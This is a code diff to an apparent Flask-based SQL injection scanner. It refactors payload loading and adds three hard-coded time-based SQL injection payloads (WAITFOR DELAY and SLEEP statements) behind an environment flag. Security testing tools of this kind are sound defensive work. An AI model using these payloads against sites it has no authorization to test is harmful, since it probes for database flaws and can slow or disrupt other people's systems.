@@ -1,4 +1,5 @@
 from flask import Flask, request, jsonify, send_file # type: ignore
+from pathlib import Path
 from urllib.parse import urljoin, urlsplit # type: ignore
 from bs4 import BeautifulSoup # type: ignore
 from flask_cors import CORS # type: ignore
@@ -97,11 +98,32 @@ def safe_request(method, url, max_redirects=5, **kwargs):
 
     raise ValueError("Too many redirects")
 
-def load_payloads(filepath = "payloads.txt"):
-    """Load SQL injection payloads from a file."""
-    with open(filepath, "r") as file:
-        payloads = [line.strip() for line in file if line.strip()]
-    return payloads
+DEFAULT_PAYLOADS_PATH = Path(__file__).resolve().parent / "payloads.txt"
+TIME_BASED_PAYLOADS = (
+    "'; WAITFOR DELAY '0:0:5'; --",
+    "' AND SLEEP(5); --",
+    "' OR SLEEP(5); --",
+)
+
+
+def load_payloads(filepath=None, include_time_based=None):
+    """Load deduplicated non-destructive SQL injection payloads relative to app.py."""
+    path = Path(filepath) if filepath is not None else DEFAULT_PAYLOADS_PATH
+    with path.open("r", encoding="utf-8") as file:
+        payloads = [
+            line.strip()
+            for line in file
+            if line.strip() and not line.lstrip().startswith("#")
+        ]
+
+    if include_time_based is None:
+        include_time_based = (
+            os.environ.get("ENABLE_TIME_BASED_CHECKS", "").lower() in {"1", "true", "yes"}
+        )
+    if include_time_based:
+        payloads.extend(TIME_BASED_PAYLOADS)
+
+    return list(dict.fromkeys(payloads))
 
 def get_forms(url):
     soup = BeautifulSoup(safe_request("GET", url).content, "html.parser")
